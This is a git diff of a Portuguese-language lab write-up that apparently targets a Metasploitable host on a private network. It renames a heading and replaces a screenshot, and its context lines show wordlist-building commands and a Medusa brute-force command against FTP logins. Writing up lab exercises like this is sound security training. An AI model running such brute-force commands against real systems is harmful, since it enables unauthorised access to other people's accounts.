@@ -33,7 +33,7 @@ echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
 ```bash
 echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
 ```
-## 3. Brute-force attack com Medusa
+## 3. Brute-force attack com Medusa + Validação
 
 ```bash
 medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
@@ -41,7 +41,8 @@ medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
 
 
 
-<img width="1322" height="517" alt="image" src="https://github.com/user-attachments/assets/a844f99d-17af-436c-aa4b-1dddc0e99289" />
+<img width="1360" height="747" alt="image" src="https://github.com/user-attachments/assets/c0cace68-2ee9-4efa-bde0-cad80460183d" />
+
 
 
 ## 2. Reconhecimento
